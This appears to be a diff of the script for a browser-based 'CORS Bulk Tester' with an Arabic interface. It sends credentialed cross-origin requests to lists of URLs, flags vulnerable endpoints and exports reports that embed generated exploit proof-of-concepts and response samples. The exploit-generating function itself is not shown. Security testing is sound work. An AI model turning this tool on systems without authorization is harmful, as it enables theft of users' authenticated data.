+document.addEventListener('click', (e) => {
+  const btn = e.target.closest('button[data-exploit-id]');
+  if (!btn) return;
+  const id = btn.getAttribute('data-exploit-id');
+  const code = state.exploitStore[id];
+  if (!code) return;
+  navigator.clipboard.writeText(code).then(() => {
+    const old = btn.textContent;
+    btn.textContent = '✅ تم النسخ';
+    setTimeout(() => { btn.textContent = old; }, 1500);
+  }).catch(err => alert('فشل النسخ: ' + err.message));
 });
+
+/* ============================================================
+   FILTER
+   ============================================================ */
+function setFilter(f) {
+  state.filter = f;
+  document.querySelectorAll('.filters button').forEach(b => {
+    b.classList.toggle('active', b.dataset.filter === f);
+  });
+  renderResults();
+}
+
+/* ============================================================
+   BATCH RUNNER
+   ============================================================ */
+async function startBatch() {
+  if (state.testing) return;
+
+  const urls = parseUrls(document.getElementById('urlsInput').value);
+  if (urls.length === 0) { alert('أدخل URL واحدًا على الأقل'); return; }
+
+  const methods = [...document.querySelectorAll('#methodsBox input:checked')].map(c => c.value);
+  if (methods.length === 0) { alert('اختر method واحدًا على الأقل'); return; }
+
+  let headers = {};
+  const hdrRaw = document.getElementById('headers').value.trim();
+  if (hdrRaw) {
+    try { headers = JSON.parse(hdrRaw); }
+    catch (e) { alert('JSON للترويسات غير صحيح: ' + e.message); return; }
+  }
+
+  const body = document.getElementById('body').value.trim();
+  const creds = document.getElementById('creds').value;
+  const delay = parseInt(document.getElementById('delay').value) || 200;
+  const dualMode = document.getElementById('dualMode').checked;
+
+  state.testing = true;
+  state.abort = false;
+  document.getElementById('startBtn').disabled = true;
+  document.getElementById('stopBtn').disabled = false;
+
+  const credsList = dualMode ? ['include', 'omit'] : [creds];
+  const totalTasks = urls.length * methods.length * credsList.length;
+  let doneTasks = 0;
+
+  for (const url of urls) {
+    for (const method of methods) {
+      for (const c of credsList) {
+        if (state.abort) break;
+
+        const result = await testOne(url, method, c, headers, body);
+        state.results.push(result);
+
+        doneTasks++;
+        const pct = Math.round((doneTasks / totalTasks) * 100);
+        document.getElementById('progressFill').style.width = pct + '%';
+        document.getElementById('progressText').textContent =
+          'تقدم: ' + doneTasks + '/' + totalTasks + ' (' + pct + '%) — آخر: ' +
+          method + ' ' + (url.split('/').filter(Boolean).pop() || url);
+
+        renderResults();
+        if (delay > 0) await sleep(delay);
+      }
+      if (state.abort) break;
+    }
+    if (state.abort) break;
+  }
+
+  state.testing = false;
+  document.getElementById('startBtn').disabled = false;
+  document.getElementById('stopBtn').disabled = true;
+  document.getElementById('progressText').textContent =
+    state.abort ? '⏹️ تم الإيقاف' : '✅ انتهى — ' + state.results.length + ' نتيجة';
+
+  const vulnCount = state.results.filter(r => r.classification === 'VULN').length;
+  setFilter(vulnCount > 0 ? 'VULN' : 'all');
+}
+
+function stopBatch() { state.abort = true; }
+
+function clearResults() {
+  if (state.testing) { alert('أوقف الاختبار أولًا'); return; }
+  if (!confirm('مسح جميع النتائج؟')) return;
+  state.results = [];
+  state.exploitStore = {};
+  document.getElementById('progressFill').style.width = '0%';
+  document.getElementById('progressText').textContent = 'لم يبدأ الاختبار';
+  renderResults();
+}
+
+/* ============================================================
+   EXPORT: MARKDOWN
+   ============================================================ */
+function downloadReport() {
+  const vulns = state.results.filter(r => r.classification === 'VULN');
+  const samesite = state.results.filter(r => r.classification === 'SAMESITE_BLOCKED');
+  const corsBlocked = state.results.filter(r => r.classification === 'CORS_BLOCKED');
+
+  const L = [];
+  L.push('# CORS Vulnerability Report');
+  L.push('');
+  L.push('**Date:** ' + new Date().toISOString());
+  L.push('**Origin used:** `' + location.origin + '`');
+  L.push('**Total tests:** ' + state.results.length);
+  L.push('');
+  L.push('## Summary');
+  L.push('| Category | Count |');
+  L.push('|---|---|');
+  L.push('| 🔥 Vulnerable | ' + vulns.length + ' |');
+  L.push('| ⚠️ SameSite/Auth | ' + samesite.length + ' |');
+  L.push('| ❌ CORS blocked | ' + corsBlocked.length + ' |');
+  L.push('| ℹ️ Other | ' + (state.results.length - vulns.length - samesite.length - corsBlocked.length) + ' |');
+  L.push('');
+
+  if (vulns.length) {
+    L.push('## 🔥 Vulnerable Endpoints');
+    L.push('');
+    vulns.forEach((v, i) => {
+      L.push('### ' + (i + 1) + '. ' + v.method + ' `' + v.url + '`');
+      L.push('');
+      L.push('- **Status:** ' + v.status);
+      L.push('- **Credentials:** ' + v.creds);
+      L.push('- **ACAO:** ' + (v.acao || '_not visible_'));
+      L.push('- **ACAC:** ' + (v.acac || '_not visible_'));
+      if (v.sensitive.length) L.push('- **Sensitive fields:** `' + v.sensitive.join(', ') + '`');
+      L.push('- **Response length:** ' + v.bodyLength + ' bytes');
+      L.push('');
+      L.push('#### Exploit PoC');
+      L.push('');
+      L.push('```html');
+      L.push(generateExploit(v));
+      L.push('```');
+      L.push('');
+      L.push('#### Response Sample');
+      L.push('');
+      L.push('```');
+      L.push(v.bodyText.slice(0, 1000));
+      L.push('```');
+      L.push('');
+    });
+  }
+
+  if (samesite.length) {
+    L.push('## ⚠️ SameSite/Auth Blocked');
+    L.push('');
+    L.push('CORS يسمح بقراءة الرد، لكن الكوكيز لم تُرسل (SameSite=Lax افتراضي) أو النقطة تتطلب Authorization.');
+    L.push('');
+    L.push('| URL | Method | Status |');
+    L.push('|---|---|---|');
+    samesite.forEach(s => L.push('| `' + s.url + '` | ' + s.method + ' | ' + s.status + ' |'));
+    L.push('');
+  }
+
+  if (corsBlocked.length) {
+    L.push('## ❌ CORS Blocked');
+    L.push('');
+    L.push('الخادم لا يسمح بأصلنا (لا ACAO مطابق)، أو preflight فشل، أو خطأ TLS.');
+    L.push('');
+    L.push('| URL | Method | Error |');
+    L.push('|---|---|---|');
+    corsBlocked.forEach(c => L.push('| `' + c.url + '` | ' + c.method + ' | ' + (c.error || 'NetworkError') + ' |'));
+    L.push('');
+  }
+
+  L.push('---');
+  L.push('_Generated by CORS Bulk Tester — All-in-One_');
+
+  const blob = new Blob([L.join('\n')], { type: 'text/markdown;charset=utf-8' });
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement('a');
+  a.href = url;
+  a.download = 'cors-report-' + Date.now() + '.md';
+  a.click();
+  URL.revokeObjectURL(url);
+}
+
+/* ============================================================
+   EXPORT: JSON
+   ============================================================ */
+function downloadJSON() {
+  const data = {
+    generated: new Date().toISOString(),
+    origin: location.origin,
+    total: state.results.length,
+    summary: {
+      vuln: state.results.filter(r => r.classification === 'VULN').length,
+      samesite: state.results.filter(r => r.classification === 'SAMESITE_BLOCKED').length,
+      cors_blocked: state.results.filter(r => r.classification === 'CORS_BLOCKED').length,
+      other: state.results.filter(r => r.classification === 'OTHER').length
+    },
+    results: state.results
+  };
+  const blob = new Blob([JSON.stringify(data, null, 2)], { type: 'application/json' });
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement('a');
+  a.href = url;
+  a.download = 'cors-results-' + Date.now() + '.json';
+  a.click();
+  URL.revokeObjectURL(url);
+}
+
+/* ============================================================
+   INIT
+   ============================================================ */
+updateUrlCount();
+renderResults();
 </script>
 </body>
 </html>
